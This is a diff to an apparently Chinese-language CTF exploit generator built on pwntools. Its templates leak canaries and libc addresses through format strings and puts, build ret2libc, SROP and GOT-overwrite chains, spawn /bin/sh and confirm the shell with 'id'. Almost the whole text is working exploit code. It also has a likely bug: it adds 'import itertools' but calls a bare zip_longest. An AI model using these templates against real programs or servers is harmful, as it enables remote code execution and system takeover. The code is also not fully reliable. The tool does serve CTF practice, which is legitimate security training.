 BIN = os.path.abspath(os.environ.get("BIN", sys.argv[1] if len(sys.argv) > 1 else {binary_rel!r}))
@@ -2626,7 +2772,9 @@ def leak(io):
         io.recvuntil(PROMPT, timeout=3)
     io.sendline(f"%{{LEAK_IDX}}$s".encode().ljust(LEAK_PAD, b" ") + p32(GOT))
     data = io.recv(timeout=2)
-    seg = data.split(b"Repeater:", 1)[-1].lstrip(b"\n")
+    # 按 PREFIX 长度切掉程序输出的前缀（如 "Repeater:"），不要写死前缀文本
+    head = data.lstrip(b"\n")
+    seg = head[PREFIX:].lstrip(b"\n") if len(head) >= PREFIX else b""
     if len(seg) < 4:
         return None, None
     leakv = u32(seg[:4])
@@ -2653,7 +2801,8 @@ def attempt():
                 io.recvuntil(PROMPT, timeout=10)
             io.sendline((b";" if PREFIX else b"") + CMD.encode())
             out = io.recvall(timeout=3)
-            return (b"uid=" in out or b"flag{{" in out
+            return (b"uid=" in out
+                    or bool(re.search(rb"(?:flag|CTF|ctfshow|DASCTF)\{{[A-Za-z0-9_!:-]+\}}", out))
                     or (SUCCESS and SUCCESS.encode() in out))
         variants = []
         if lo >= PREFIX and hi >= lo:
@@ -2677,9 +2826,11 @@ def attempt():
                 # alarm(3)：直接执行命令，不切交互
                 io.sendline((b";" if PREFIX else b"") + CMD.encode())
                 out = io.recvall(timeout=3)
-                return (b"uid=" in out or b"flag{{" in out
+                return (b"uid=" in out
+                        or bool(re.search(rb"(?:flag|CTF|ctfshow|DASCTF)\{{[A-Za-z0-9_!:-]+\}}", out))
                         or (SUCCESS and SUCCESS.encode() in out))
-    except Exception:
+    except Exception as e:
+        log.debug(f"attempt failed: {{e!r}}")
         return False
     return False
 
@@ -2701,7 +2852,10 @@ if __name__ == "__main__":
         log.info(f"base = {{hex(base)}}（远程交互请手工改 GOT 写）")
         io.interactive()
     elif os.environ.get("CHECK"):
-        check()
+        ok = check()
+        if ok:
+            print("[CHECK-OK]")
+        sys.exit(0 if ok else 1)
     elif not check():
         log.failure("fmt-libc32 失败：检查 LEAK_IDX / LEAK_PAD / LIBC")
         sys.exit(1)
@@ -2715,6 +2869,7 @@ CANARY_RET2LIBC_TEMPLATE = r'''#!/usr/bin/env python3
 # 流程：gift 里 %N$p 泄漏 canary -> vuln 溢出泄漏 puts -> 回到 main
 #       -> 第二次 gift/vuln -> system("/bin/sh")
 from pwn import *
+import itertools
 import os, sys
 
 # ================= 可改参数 =================
@@ -2759,7 +2914,7 @@ def _b(x):
     return x.encode().decode("unicode_escape").encode("latin1")
 
 def prelude(io):
-    for w, s in zip(PRE_WAIT, PRE_SEND):
+    for w, s in zip_longest(PRE_WAIT, PRE_SEND, fillvalue=""):
         if w:
             io.recvuntil(_b(w), timeout=5)
         if s:
@@ -2815,7 +2970,8 @@ def attempt(idx, a1, a2):
         io.sendline(b"echo __PWNED__; id; exit")
         out = io.recvall(timeout=3)
         return b"__PWNED__" in out or (SUCCESS and SUCCESS.encode() in out)
-    except Exception:
+    except Exception as e:
+        log.debug(f"attempt failed: {{e!r}}")
         return False
 
 def check():
@@ -2832,22 +2988,24 @@ def check():
 if __name__ == "__main__":
     if elf.pie:
         log.warning("PIE：本模板只处理非 PIE")
-    r = check() if os.environ.get("CHECK") else check()
+    r = check()
     if r is None:
         log.failure("canary-ret2libc 失败：检查 PADDING / LEAK_IDX / LIBC")
         sys.exit(1)
-    if not os.environ.get("CHECK"):
-        io = start()
-        canary = leak_canary(io, r[0])
-        if VULN_PROMPT: io.recvuntil(VULN_PROMPT, timeout=3)
-        io.sendline(stage1(canary, r[1]))
-        raw = io.recv(6, timeout=3)
-        base = u64(raw.ljust(8, b"\x00")) - PUTS_OFF
-        if GIFT_PROMPT: io.recvuntil(GIFT_PROMPT, timeout=3)
-        io.sendline(f"%{{r[0]}}$p".encode()); io.recvline(timeout=2)
-        if VULN_PROMPT: io.recvuntil(VULN_PROMPT, timeout=3)
-        io.sendline(stage2(canary, r[2], base))
-        io.interactive()
+    if os.environ.get("CHECK"):
+        print("[CHECK-OK]")
+        sys.exit(0)
+    io = start()
+    canary = leak_canary(io, r[0])
+    if VULN_PROMPT: io.recvuntil(VULN_PROMPT, timeout=3)
+    io.sendline(stage1(canary, r[1]))
+    raw = io.recv(6, timeout=3)
+    base = u64(raw.ljust(8, b"\x00")) - PUTS_OFF
+    if GIFT_PROMPT: io.recvuntil(GIFT_PROMPT, timeout=3)
+    io.sendline(f"%{{r[0]}}$p".encode()); io.recvline(timeout=2)
+    if VULN_PROMPT: io.recvuntil(VULN_PROMPT, timeout=3)
+    io.sendline(stage2(canary, r[2], base))
+    io.interactive()
 '''
 
 
@@ -2876,7 +3034,11 @@ libc = ELF(LIBC, checksec=False)
 LEAK_OFF = libc.sym[LEAK_SYM]
 LEAK_PLT = elf.plt[LEAK_SYM]
 LEAK_GOT = elf.got[LEAK_SYM]
-RET = ROP(elf).find_gadget(["ret"])[0]
+_ret = ROP(elf).find_gadget(["ret"])
+if not _ret:
+    log.failure("ret2libc-32: 二进制内没有 ret gadget，无法做栈对齐")
+    sys.exit(2)
+RET = _ret[0]
 context.arch = elf.arch
 context.log_level = os.environ.get("LOG", "debug")
 
@@ -2935,7 +3097,8 @@ def attempt(a1, a2):
         ok = b"__PWNED__" in io.recvall(timeout=3)
         io.close()
         return ok
-    except Exception:
+    except Exception as e:
+        log.debug(f"attempt failed: {{e!r}}")
         return False
 
 
@@ -2950,7 +3113,10 @@ def check():
 
 
 if __name__ == "__main__":
-    sys.exit(0 if check() else 1)
+    r = check()
+    if r:
+        print("[CHECK-OK]")
+    sys.exit(0 if r else 1)
 '''
 
 RET2LIBC_TEMPLATE = r'''#!/usr/bin/env python3
@@ -2960,6 +3126,7 @@ RET2LIBC_TEMPLATE = r'''#!/usr/bin/env python3
 # 思路：puts(puts@got) 泄漏 libc 基址 -> 返回 main 再打一次 -> system("/bin/sh")
 # 阶段：recon -> offset -> address(leak) -> primitive(ROP 读写) -> target
 from pwn import *
+import itertools
 import os, sys
 
 # ================= 可改参数 =================
@@ -3003,7 +3170,7 @@ def _b(x):
     return x.encode().decode("unicode_escape").encode("latin1")
 
 def prelude(io):
-    for w, s in zip(PRE_WAIT, PRE_SEND):
+    for w, s in zip_longest(PRE_WAIT, PRE_SEND, fillvalue=""):
         if w:
             io.recvuntil(_b(w), timeout=5)
         if s:
@@ -3064,7 +3231,8 @@ def attempt_normal(align):
         sleep(0.5)
         io.sendline(b"echo __PWNED__; id; exit")
         return b"__PWNED__" in io.recvall(timeout=3)
-    except Exception:
+    except Exception as e:
+        log.debug(f"attempt failed: {{e!r}}")
         return False
 
 def attempt_og(off, align):
@@ -3082,7 +3250,8 @@ def attempt_og(off, align):
         sleep(0.5)
         io.sendline(b"echo __PWNED__; id; exit")
         return b"__PWNED__" in io.recvall(timeout=3)
-    except Exception:
+    except Exception as e:
+        log.debug(f"attempt failed: {{e!r}}")
         return False
 
 def attempt(align):
@@ -3112,7 +3281,10 @@ if __name__ == "__main__":
         io.sendline(shell_stage(leak, 1 - (ALIGN & 1)))
         io.interactive()
     elif os.environ.get("CHECK"):
-        check()
+        r = check()
+        if r is not None:
+            print("[CHECK-OK]")
+        sys.exit(0 if r is not None else 1)
     else:
         a = check()
         if a is None:
@@ -3128,10 +3300,14 @@ if __name__ == "__main__":
 
 def run_check(out, binary):
     env = dict(os.environ, CHECK="1")
-    r = subprocess.run([sys.executable, out, binary], env=env,
-                       capture_output=True, text=True, timeout=180)
+    try:
+        r = subprocess.run([sys.executable, out, binary], env=env,
+                           capture_output=True, text=True, timeout=180)
+    except subprocess.TimeoutExpired:
+        return False, "CHECK 超时"
     text = r.stdout + r.stderr
-    ok = "[OK]" in text
+    # 只认行首的专用标记 [CHECK-OK]：目标程序自身的 "[OK]" 输出不再算通过
+    ok = re.search(r"(?m)^\[CHECK-OK\]", text) is not None
     return ok, text
 
 
@@ -3141,7 +3317,6 @@ LIBC_SEARCH_GLOBS = [
     os.path.expanduser("~/tools/libc-candidates/*"),
     "/mnt/work-host/题型/libc/*/*/libc.so.6",
     "/mnt/work-host/题型/libc/*/*/lib/*.so.6",
-    "/tmp/playfmt/*.so",
 ]
 
 
@@ -3254,7 +3429,7 @@ def main():
     ap.add_argument("--pop-rax", default="",
                     help="srop: pop rax; syscall 的地址（不给则搜索）")
     ap.add_argument("--syscall", default="",
-                    help="srop: syscall 地址（默认 POP_RAX+2）")
+                    help="srop: syscall 地址（默认 POP_RAX+1）")
     ap.add_argument("--srop-data", default="",
                     help="srop: 第二阶段写入的固定地址（默认 elf.bss()）")
     ap.add_argument("--stage2-offset", type=lambda x: int(x, 0), default=0x200,
@@ -3407,7 +3582,7 @@ def main():
         args.libc = resolve_libc_ver(args.libc_ver, elf.bits)
 
     padding = args.padding
-    if padding is None and args.auto_pad and args.mode not in ("pie-leak-fmt", "strlen-append"):
+    if padding is None and args.auto_pad and args.mode not in ("fmtstr", "fmt-libc32", "pie-leak-fmt", "strlen-append", "fmt-write", "fmt-two-stage", "fmt-menu", "fmt-bytewise", "fmt-one-shot", "fmt-login"):
         padding = detect_padding(args.binary, elf)
         if padding is None:
             sys.exit("[-] 自动探测 padding 失败，请加 --padding N")
@@ -3501,9 +3676,9 @@ def main():
             pop_rax = int(args.pop_rax, 0)
         else:
             try:
-                pop_rax = next(elf.search(asm("pop rax; syscall")))
+                pop_rax = next(elf.search(asm("pop rax; syscall; ret")))
             except Exception:
-                sys.exit("[-] 没找到 pop rax; syscall，请用 --pop-rax/--syscall")
+                sys.exit("[-] 没找到 pop rax; syscall; ret，请用 --pop-rax/--syscall")
         syscall = int(args.syscall, 0) if args.syscall else pop_rax + 1
         data = int(args.srop_data, 0) if args.srop_data else elf.bss()
         print(f"[*] srop: pop_rax={pop_rax:#x} syscall={syscall:#x} data={data:#x}")
@@ -3622,7 +3797,8 @@ def main():
             sys.exit("[-] canary-got 需要目标函数符号（--symbol get_flag）")
         code = CANARY_GOT_TEMPLATE.format(
             symbol=symbol, got_sym=args.got_sym, fmt_idx=args.fmt_idx or 7,
-            success=args.success, loader=args.loader, libdir=args.libdir, **common
+            cmd=args.cmd, success=args.success,
+            loader=args.loader, libdir=args.libdir, **common
         )
     elif mode == "seccomp-orw":
         if elf.bits != 64:
@@ -3902,6 +4078,21 @@ def main():
                     print(f"[HINT] {suggestion(reason)}")
                     if reason == "target-reached":
                         break
+            else:
+                # 通用取证：没有模式专属 payload 时，用 padding 填充 + 目标地址
+                #（fmt 类模式没有 padding 时用循环模式）跑一次 gdb 归因
+                try:
+                    win = elf.sym[symbol] + sym_off if symbol else None
+                except Exception:
+                    win = None
+                if padding is not None:
+                    p = b"A" * padding + (p64(win) if win and elf.bits == 64
+                                          else win.to_bytes(4, "little") if win else b"")
+                else:
+                    p = cyclic(512, n=elf.bytes)
+                reason, rip = diagnose(args.binary, p, elf, expected=win)
+                print(f"[DIAG] align=0 reason={reason} rip={hex(rip) if rip else None}")
+                print(f"[HINT] {suggestion(reason)}")
             sys.exit(0 if ok else 1)
 
 
